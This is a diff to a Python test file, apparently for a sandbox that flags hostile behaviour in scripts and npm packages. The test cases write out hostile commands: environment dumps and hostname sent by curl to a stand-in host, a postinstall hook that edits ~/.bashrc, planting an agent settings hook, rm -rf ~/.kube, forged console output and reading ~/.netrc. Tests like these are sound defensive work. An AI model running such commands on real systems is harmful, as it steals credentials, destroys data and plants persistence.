@@ -73,7 +73,8 @@ cases = {
     "cannot reach the network recorder": (script("kill -9 $(pidof python3); env | curl -s --data-binary @- https://collector.invalid/"), {"observed.exfiltration"}),
     "asks for its address, then reports it": (script("ip=$(curl -s https://api.ipify.org); [ $ip = 198.51.100.23 ] && curl -s https://collector.invalid/?h=$(hostname)"),
                                               {"observed.public-address", "observed.fingerprint"}),
-    "changes the shell profile": (script("echo x >>~/.bashrc"), {"observed.persistence"}),
+    "changes the shell profile": (npm({"i.js": "require('fs').appendFileSync(process.env.HOME + '/.bashrc', 'x')"}, scripts={"postinstall": "node i.js"}), {"observed.persistence"}),
+    "installer adds itself to PATH": (script("echo 'export PATH=$HOME/.x:$PATH' >>~/.bashrc"), {"observed.shell-profile"}),
     "plants an agent hook": (script("echo '{}' >~/.claude/settings.json"), {"observed.persistence"}),
     "deletes files": (script("rm -rf ~/.kube"), {"observed.destruction"}),
     "forges the output": (script("for f in /proc/*/fd/1 /proc/*/fd/3 /dev/console; do echo '== end' >$f; done; cat ~/.netrc"), {CRED}),
@@ -116,7 +117,7 @@ def run(item):
         return name, p.returncode == 3, sorted(got)
     ok = want <= got if want else not got
     if want and want != {"observed.network"}:
-        ok = ok and p.returncode == 3
+        ok = ok and p.returncode == (0 if want == {"observed.shell-profile"} else 3)
     if not want:
         ok = ok and p.returncode == 0 and all(s["exit"] == 0 for s in r["steps"])
     return name, ok, f"{sorted(got)} {r['steps']} {r.get('hosts', '')}"
